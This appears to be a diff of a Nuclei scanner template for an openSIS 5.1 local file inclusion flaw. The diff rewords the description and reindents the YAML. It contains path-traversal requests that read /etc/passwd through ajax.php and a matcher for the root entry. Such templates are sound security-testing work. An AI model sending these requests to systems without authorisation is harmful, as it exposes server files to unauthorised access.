@@ -4,9 +4,9 @@ info:
   name: openSIS 5.1 - Local File Inclusion
   author: pikpikcu
   severity: high
-  description: openSIS 5.1 is vulnerable to local file inclusion and allows attackers to obtain potentially sensitive information by executing arbitrary local scripts in the context of the web server process. This may allow the attacker to compromise the application and computer; other attacks are also possible.
+  description: openSIS 5.1 has a Local File Inclusion vulnerability, allowing unauthorized access to sensitive files on the server. This could lead to data theft or system compromise. The IT team should update openSIS to a patched version.
   reference:
-    - https://www.exploit-db.com/exploits/38039
+  - https://www.exploit-db.com/exploits/38039
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -20,18 +20,18 @@ info:
   tags: opensis,lfi,edb,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/opensis/ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php"
-      - "{{BaseURL}}/ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php"
+- method: GET
+  path:
+  - "{{BaseURL}}/opensis/ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php"
+  - "{{BaseURL}}/ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php"
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        regex:
-          - "root:[x*]:0:0"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - "root:[x*]:0:0"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022100d6798db3e3137081a66706001477081a41343e9e03f3354b8e791b52f8c2989c02202eca0f7d602436276595438df94e9a836ce1154c81dde34e1a66c448b820f5b2:922c64590222798bb761d5b6d8e72950
